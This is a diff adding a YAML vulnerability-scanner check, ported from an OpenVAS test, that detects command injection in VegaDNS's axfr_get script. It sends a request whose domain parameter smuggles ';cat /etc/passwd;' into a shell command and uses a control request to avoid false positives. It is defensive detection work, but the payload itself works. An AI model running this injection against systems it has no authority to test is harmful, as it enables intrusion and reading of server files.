@@ -1,0 +1,96 @@
+# VegaDNS axfr_get command injection (no CVE)
+#
+# The axfr_get script of VegaDNS passes its domain parameter to a shell command, so a value such as ";cat /etc/passwd;"
+# runs that command on the server and its output is returned in the page.
+#
+# Detection (QoD 75), under /vegadns, /VegaDNS and the web root: GET axfr_get?hostname=noctis&domain=%3bcat+/etc/passwd%3b
+# must return a "root:...:0:0:" entry. Control: the same request with a random absent file name instead of passwd must
+# not return one (a catch-all responder or honeypot is not reported; a control that did not answer gives no finding).
+# Only the world-readable file is read.
+#
+# Ported from OpenVAS/Greenbone NVT 2016/gb_vegadns_rce_vuln.nasl (GPL-2.0-only)
+# (OID 1.3.6.1.4.1.25623.1.0.809037). Improvement: absent-file control; the NVT matches the reply of one request.
+uid: 0c4d0107-3f4a-4434-9acd-2ad9d260a707
+name: "VegaDNS axfr_get command injection"
+description: |
+  The axfr_get script of VegaDNS passes its domain parameter to a shell command without sanitising it, so an attacker
+  can run commands on the server.
+
+  This check requests axfr_get under /vegadns, /VegaDNS and the web root with the domain value ";cat /etc/passwd;" and
+  reports the application when a passwd entry comes back. A control request that reads a random absent file must not
+  return such an entry. Only a world-readable file is read.
+cves: []
+severity: high
+category: rce
+confidence_base: 0.30
+tags: [vegadns, dns, command-injection]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://github.com/shupp/VegaDNS"
+  # OpenVAS/Greenbone NASL 2016/gb_vegadns_rce_vuln.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ ctl: "nx" + rand_hex(5) }
+    store_as: g
+
+  - id: init-pw
+    action: set_var
+    var_name: pw
+    var_value: {connected: false, banner: ""}
+    loop:
+      var: dir
+      over: ["/vegadns", "/VegaDNS", ""]
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: ""}
+
+  - id: passwd
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/axfr_get?hostname=noctis&domain=%3bcat+/etc/passwd%3b HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: pw
+
+  - id: gate
+    action: script
+    code: |
+      let b = if type_of(pw.banner) == "string" { pw.banner } else { "" };
+      #{ ok: pw.connected && ereg("^HTTP/1[.][01] 200", b) && ereg("root:.*:0:0:", b) }
+    store_as: m
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    condition: "m.ok"
+    send: "GET {{dir}}/axfr_get?hostname=noctis&domain=%3bcat+/etc/{{g.ctl}}%3b HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: ctl
+
+  - id: verdict
+    action: script
+    code: |
+      let b = if type_of(ctl.banner) == "string" { ctl.banner } else { "" };
+      #{ ok: m.ok && ctl.connected && b != "" && !ereg("root:.*:0:0:", b) }
+    store_as: v
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "VegaDNS axfr_get command injection"
+        description: "The domain parameter of axfr_get ran an injected cat command: the reply carried a passwd entry, while the same request for a random absent file did not."
+        remediation: "Upgrade VegaDNS to a release that fixes axfr_get, or remove the script and restrict access to the application."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{dir}}/axfr_get?hostname=noctis&domain=;cat /etc/passwd; on port {{port}} returned a passwd entry; a random file name did not"
+      stop: true
